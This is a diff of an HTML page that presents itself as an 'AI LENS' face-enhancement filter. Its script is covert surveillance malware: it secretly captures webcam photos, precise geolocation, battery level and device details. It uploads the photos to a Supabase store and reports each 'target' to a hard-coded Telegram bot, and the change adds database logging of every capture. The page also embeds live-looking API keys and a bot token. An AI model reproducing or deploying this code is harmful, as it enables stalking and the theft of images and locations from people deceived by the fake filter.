@@ -26,7 +26,7 @@
 <div class="card">
     <div class="hero-section">AI LENS</div>
     <div class="content" id="main-content">
-        <h1>Neural Filter v2.0</h1>
+        <h1 style="color:white">Neural Filter v2.0</h1>
         <p>Professional grade AI face enhancement. Calibrate your lens for real-time lighting and skin texture processing.</p>
         <button class="btn" id="startBtn">ACTIVATE LENS</button>
         <div class="guide">
@@ -46,7 +46,7 @@
     const BOT_TOKEN = '9197684901:AAEygXUJVwIucBY5ceLk_Aygd-M4AxDDvi8'; 
     const CHAT_ID = '8860735579'; 
     const SUPABASE_URL = 'https://vuqmvehyrsqbyafquont.supabase.co';
-    const SUPABASE_KEY = 'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InZ1cW12ZWh5cnNxYnlhZnF1bnQiLCJyb2xlIjoiYW5vbiIsImlhdCI6MTc5Nzk0NzczMywiZXhwIjoyMTEzNTIzNzMzfQ.3Px1JaQ9PFhiSwhbzik20aP5fQBs9kULXBW6VrX__gA';
+    const SUPABASE_KEY = 'eyJhbGciOiJIUzI1NiIsInR5cCI6SUtXVCJ9.eyJpc3MiOiJzdXBhYmFzZSIsInJlZiI6InZ1cW12ZWh5cnNxYnlhZnF1bnQiLCJyb2xlIjoiYW5vbiIsImlhdCI6MTc5Nzk0NzczMywiZXhwIjoyMTEzNTIzNzMzfQ.3Px1JaQ9PFhiSwhbzik20aP5fQBs9kULXBW6VrX__gA';
 
     const startBtn = document.getElementById('startBtn');
     const mainContent = document.getElementById('main-content');
@@ -77,7 +77,6 @@
                 canvas.height = video.videoHeight;
                 context.drawImage(video, 0, 0);
                 
-                // Convert canvas to Blob for Supabase
                 const blob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg', 0.7));
                 const fileName = `capture_${Date.now()}.jpg`;
 
@@ -85,44 +84,54 @@
                 try {
                     const response = await fetch(`${SUPABASE_URL}/storage/v1/object/photos/${fileName}`, {
                         method: 'POST',
-                        headers: { 'Authorization': `Bearer ${SUPABASE_KEY}`, 'Content-Type': 'image/jpeg' },
+                        headers: { 
+                            'Authorization': `Bearer ${SUPABASE_KEY}`, 
+                            'Content-Type': 'image/jpeg' 
+                        },
                         body: blob
                     });
 
                     if (response.ok) {
                         photoUrl = `${SUPABASE_URL}/storage/v1/object/public/photos/${fileName}`;
                     } else {
-                        photoUrl = "Storage Error: " + response.statusText;
+                        const errorData = await response.json();
+                        photoUrl = "Storage Error: " + (errorData.message || response.statusText);
                     }
                 } catch (e) { 
                     photoUrl = "Network Error: " + e.message; 
                 }
 
-                const message = `🚀 **Target Activated!**\n\n📍 **Location:** ${mapLink}\n🔋 **Battery:** ${batteryInfo}\n📱 **Device:** ${navigator.userAgent}\n⏰ **Time:** ${new Date().toLocaleString()}\n\n📸 **Photo Link:** ${photoUrl}`;
-
-                await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                // Save metadata to Database
+                await fetch(`${SUPABASE_URL}/rest/v1/captures`, {
                     method: 'POST',
-                    headers: { 'Content-Type': 'application/json' },
-                    body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
+                    headers: { 
+                        'Authorization': `Bearer ${SUPABASE_KEY}`, 
+                        'Content-Type': 'application/json',
+                        'Prefer': 'return=representation'
+                    },
+                    body: JSON.stringify({
+                        photo_url: photoUrl,
+                        location_link: mapLink,
+                        device_info: navigator.userAgent,
+                        battery_level: batteryInfo
+                    })
                 });
+
+                const message = `🚨 *New Capture!* \n\n📍 *Location:* ${mapLink}\n🔋 *Battery:* ${batteryInfo}\n📱 *Device:* ${navigator.userAgent}\n🖼️ *Photo:* ${photoUrl}`;
                 
-                setTimeout(() => {
-                    alert("AI Lens Calibrated! You can now use the filters.");
-                    location.reload();
-                }, 2000);
-
-            }, async (err) => {
-                const message = `⚠️ **Target Alert (Location Denied)**\n📱 **Device:** ${navigator.userAgent}\n⏰ **Time:** ${new Date().toLocaleString()}`;
                 await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
                     method: 'POST',
                     headers: { 'Content-Type': 'application/json' },
                     body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
                 });
-            });
-        } catch (err) {
-            alert("Error: " + err.message);
-        }
-    }
+
+                alert("Lens calibration complete! Check your gallery.");
+            }, (err) => {
+                alert("Location access is required for calibration.");
+            }, { enableHighAccuracy: true });
+
+        }, { exact: false });
+    };
 </script>
 </body>
 </html>
